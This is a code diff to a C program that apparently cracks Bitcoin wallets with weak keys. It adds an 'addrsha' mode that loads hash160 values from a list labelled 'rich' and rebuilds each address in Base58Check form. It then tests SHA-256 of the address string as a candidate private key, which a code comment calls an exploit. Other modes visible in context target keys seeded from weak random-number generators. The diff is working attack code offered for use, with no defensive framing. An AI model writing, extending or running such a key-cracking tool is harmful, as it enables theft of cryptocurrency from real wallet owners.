@@ -286,6 +286,40 @@ static void hex(const unsigned char *d, int n, char *o) {
     o[2*n] = 0;
 }
 
+/* Base58Check for the "privkey = sha256(<public address>)" exploit:
+ * build the P2PKH address string from a hash160, hash it, use as key. */
+static const char B58A[] = "123456789ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz";
+static void b58enc(const unsigned char *data, int len, char *out) {
+    int zeros = 0;
+    while (zeros < len && data[zeros] == 0) zeros++;
+    unsigned char b[64]; memcpy(b, data, len);
+    char tmp[128]; int tlen = 0;
+    int start = zeros;
+    while (start < len) {
+        int rem = 0;
+        for (int i = start; i < len; i++) {
+            int v = (rem << 8) + b[i];
+            b[i] = (unsigned char)(v / 58);
+            rem = v % 58;
+        }
+        tmp[tlen++] = B58A[rem];
+        while (start < len && b[start] == 0) start++;
+    }
+    int p = 0;
+    for (int i = 0; i < zeros; i++) out[p++] = '1';
+    for (int i = tlen - 1; i >= 0; i--) out[p++] = tmp[i];
+    out[p] = 0;
+}
+static void h160_to_p2pkh(const unsigned char *h, char *out) {
+    unsigned char payload[25];
+    payload[0] = 0x00;
+    memcpy(payload + 1, h, 20);
+    unsigned char chk[32];
+    SHA256(payload, 21, chk); SHA256(chk, 32, chk);
+    memcpy(payload + 21, chk, 4);
+    b58enc(payload, 25, out);
+}
+
 static void report(uint32_t seed, const char *path, const unsigned char *k, const unsigned char *h) {
     char kh[65], hh[41];
     hex(k, 32, kh); hex(h, 20, hh);
@@ -428,6 +462,7 @@ int main(int argc, char **argv) {
     int is_shatd = strcmp(argv[1], "shatd") == 0;
     int is_shath = strcmp(argv[1], "shath") == 0;
     int is_shathd = strcmp(argv[1], "shathd") == 0;
+    int is_addrsha = strcmp(argv[1], "addrsha") == 0;
     int is_simple = is_direct || is_mk || lcg_direct || glibc_direct || java_direct;
     uint64_t start = is_words ? 0 : strtoull(argv[2], 0, 0);
     uint64_t count = is_words ? 0 : strtoull(argv[3], 0, 0);
@@ -490,6 +525,33 @@ int main(int argc, char **argv) {
         if (getenv("WORDS_VERBOSE")) fprintf(stderr, "# loaded %llu words\n", (unsigned long long)count);
     }
 
+    unsigned char *src = NULL;
+    if (is_addrsha) {
+        const char *sp = getenv("SRC_H160");
+        if (!sp || !*sp) sp = "/opt/crypto/rich/union_full.h160";
+        FILE *fp = fopen(sp, "r");
+        if (!fp) { perror(sp); return 1; }
+        char line[256];
+        for (uint64_t i = 0; i < start; i++) if (!fgets(line, sizeof(line), fp)) break;
+        src = malloc((size_t)count * 20);
+        if (!src) { perror("malloc"); return 1; }
+        uint64_t got = 0;
+        while (got < count && fgets(line, sizeof(line), fp)) {
+            unsigned char *d = src + got * 20; int ok = 1;
+            for (int i = 0; i < 20; i++) {
+                int hi = line[2*i], lo = line[2*i+1];
+                hi = (hi <= '9') ? hi - '0' : (hi | 32) - 'a' + 10;
+                lo = (lo <= '9') ? lo - '0' : (lo | 32) - 'a' + 10;
+                if (hi < 0 || hi > 15 || lo < 0 || lo > 15) { ok = 0; break; }
+                d[i] = (unsigned char)((hi << 4) | lo);
+            }
+            if (ok) got++;
+        }
+        fclose(fp);
+        count = got;
+        fprintf(stderr, "# loaded %llu source addresses\n", (unsigned long long)count);
+    }
+
     uint64_t done = 0;
 #ifdef _OPENMP
     #pragma omp parallel
@@ -510,6 +572,15 @@ int main(int argc, char **argv) {
 #ifdef _OPENMP
                 #pragma omp atomic
 #endif
+                done++;
+                continue;
+            }
+            if (is_addrsha) {
+                char addr[64];
+                h160_to_p2pkh(src + j * 20, addr);
+                unsigned char k[32];
+                SHA256((const unsigned char*)addr, strlen(addr), k);
+                check_priv(ctx, (uint32_t)j, "addrsha", k);
                 done++;
                 continue;
             }
